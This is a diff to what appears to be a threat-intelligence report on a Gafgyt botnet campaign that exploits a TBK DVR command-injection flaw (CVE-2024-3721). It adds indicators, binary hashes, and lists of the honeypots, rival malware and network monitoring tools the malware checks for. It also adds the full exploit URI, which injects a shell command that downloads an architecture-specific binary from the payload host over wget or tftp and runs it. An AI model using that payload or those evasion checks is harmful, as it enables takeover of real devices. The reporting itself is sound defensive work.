@@ -1,4 +1,5 @@
-2026-12-29 (Tuesday): TBK DVR Command Injection (CVE-2024-3721) Delivering a Multi-Architecture Loader
+2026-12-29 (Tuesday): Gafgyt TBK DVR Exploiter) Delivering a Multi-Architecture Loader
+- Updated 2027-01-01 (Friday)
 
 AUTHORS:
 
@@ -88,25 +89,126 @@ INFRASTRUCTURE MAP:
       +--> tftp (fallback)
              bga7ur4ha.silverlakewatch[.]net  <arch>
 
+BINARY ANALYSIS:
+
+List of other Malware Families the Binary checks for:
+mirai
+gafgyt
+qbot
+bashlite
+tsunami
+kaiten
+lizkebab
+torlus
+satori
+okiru
+mozi
+hajime
+xmrig
+minerd
+xmr-stak
+ethminer
+
+List of Honeypots the Malware checks for:
+/etc/cowrie
+/opt/cowrie
+/var/log/cowrie
+/home/cowrie
+/srv/cowrie
+/var/lib/cowrie
+/opt/dionaea
+/var/lib/dionaea
+/opt/tpot
+/var/log/kippo
+/etc/glastopf
+/opt/glastopf
+/var/lib/kippo
+/opt/honeyd
+/etc/honeyd
+/opt/heralding
+/etc/heralding
+/opt/honeytrap
+/etc/honeytrap
+/var/lib/honeytrap
+/opt/conpot
+/opt/beelzebub
+/opt/snare
+/opt/tanner
+/opt/honeypy
+/opt/dicompot
+/opt/elasticpot
+/opt/mailoney
+/opt/rdpy
+/opt/shockpot
+/opt/wordpot
+
+List of Tools the malware checks for:
+amun
+nepenthes
+mwcollectd
+artillery
+ipphoney
+minhp
+snort
+suricata
+zeek
+tcpdump
+tshark
+wireshark
+
 INDICATORS:
 
 IP ADDRESSES:
 
-Exploitation source, hosted on OVH SAS (AS16276), France:
-- 104.233.0.65 - sent the exploit request on 2026-12-29
+Type: ip
+Purpose: Domain Host
+Target: 202.170.75.74
+ASN: 219067
+AS Name: EGGYWALL - Chiara Conti, IT
+Prefix: 202.170.75.0/24
+
+Type: ip
+Purpose: Domain Host
+Target: 185.242.3.98
+ASN: 218063
+AS Name: RAIHAN-AS - Raihan Fauzan Hakim, ID
+Prefix: 185.242.3.0/24
+Open Ports: 22,80
+Banners: 22:SSH-2.0-OpenSSH_9.6p1 Ubuntu-3ubuntu13.20
+HTTP Codes: http:80=200
+
+Type: ip
+Purpose: Exploit Source
+Target: 104.233.0.65
+ASN: 16276
+AS Name: OVH - OVH SAS, FR
+Prefix: 104.233.0.0/24
 
 DOMAINS:
 
-- silverlakewatch[.]net - parent domain of the payload host (ownership and reputation not verified)
+Type: domain
+Target: silverlakewatch.net
 
-ADDITIONAL INDICATORS (SUBDOMAINS):
+Type: domain
+Purpose: Payload Host
+Target: hrbgc3u52.silverlakewatch.net
+ASN: 219067
+Prefix: 202.170.75.74
 
-- bga7ur4ha.silverlakewatch[.]net - payload host (HTTP and TFTP)
+Type: domain
+Purpose: Payload Host
+Target: bga7ur4ha.silverlakewatch.net
+ASN: 218063
+Prefix: 185.242.3.98
+HTTP Codes: http:80=200
 
 URIS:
 
 Exploit request (truncated in the log):
 - /device.rsp?opt=sys&cmd=___S_O_S_T_R_E_A_MAX___&mdb=;<shell script> - CVE-2024-3721 injection attempt
+
+Exact UURI Log:
+- /device.rsp?opt=sys&cmd=___S_O_S_T_R_E_A_MAX___&mdb=;trap '' HUP;cd /tmp;A=$(uname -m);case "$A" in i[3-6]86)A=i686;;armv4*)A=armv4l;;armv5*)A=armv5l;;armv6*)A=armv6l;;armv7*)A=armv7l;;esac;(wget -q -O .u http://bga7ur4ha.silverlakewatch.net:80/bins/$A||tftp -g -r $A bga7ur4ha.silverlakewatch.net);chmod 777 .u;./.u;&mdc=;
 
 Payload URLs:
 - hxxp://bga7ur4ha.silverlakewatch[.]net:80/bins/<arch> - observed URL template
@@ -122,6 +224,48 @@ HTTP request body from 104.233.0.65 (330 bytes, not a malware binary):
 - MD5: af7bf5db6ce6967978c7f52081d6b974
 - SHA1: ec36fd5edf45da34749dd186a84b512e160ba799
 - SHA256: b2b3db89c4e3495309e6fb90cdd69ce4a90b5823644ce886a3cf281c34965b36
+
+File: bin_aarch64
+Size: 798040
+MD5: 69304e2ee9e02e3330ae53b03495f434
+SHA256: e856a66f553090e600679f5a74187a9af4da1b80e5465c6794c95f39fe0ebee6
+Magika: bin_aarch64: ELF executable (executable)
+File Type: ELF 64-bit LSB executable, ARM aarch64, version 1 (SYSV), statically linked, BuildID[sha1]=6be13ad4f31042ffc5bac60998729a9b304c3037, for GNU/Linux 3.7.0, stripped
+
+File: bin_armv7l
+Size: 142800
+MD5: b9b67361e1810e8272328dff9ecb2718
+SHA256: 6e42d982c87f16c32e6b15ba34651967df6f5dec3611f350d7019811f02b2752
+Magika: bin_armv7l: ELF executable (executable)
+File Type: ELF 32-bit LSB executable, ARM, EABI4 version 1 (SYSV), statically linked, stripped
+
+File: bin_i686
+Size: 116336
+MD5: 0d19f925afbee3d4fefd7debce219205
+SHA256: 0552fa8a5819776ff607a10652c46e6cfd7efb7e42938c5b370c8c4d4734a688
+Magika: bin_i686: ELF executable (executable)
+File Type: ELF 32-bit LSB executable, Intel 80386, version 1 (SYSV), statically linked, stripped
+
+File: bin_mips
+Size: 204348
+MD5: 56c007e81c81aea3f2161fb97a410fc7
+SHA256: 74c52859b947ce97696a863b49ada432c0c5c7a79ad4d1493f0413a3793145b4
+Magika: bin_mips: ELF executable (executable)
+File Type: ELF 32-bit MSB executable, MIPS, MIPS-I version 1 (SYSV), statically linked, stripped
+
+File: bin_mipsel
+Size: 208448
+MD5: 2e0f7176fac505607aa70f02d0744e24
+SHA256: f5e725c7900895fdd9ccf1cec45c6316af3e28972cf5479434472ff7769d0bc4
+Magika: bin_mipsel: ELF executable (executable)
+File Type: ELF 32-bit LSB executable, MIPS, MIPS-I version 1 (SYSV), statically linked, stripped
+
+File: bin_x86_64
+Size: 112632
+MD5: be05b73ccd5bee2c406b77116e13b302
+SHA256: c08043c161b7ac3289f1366ce2791b0584b6f6e62f716bd38e102c35390a803b
+Magika: bin_x86_64: ELF executable (executable)
+File Type: ELF 64-bit LSB executable, x86-64, version 1 (SYSV), statically linked, stripped
 
 PIVOTS:
 
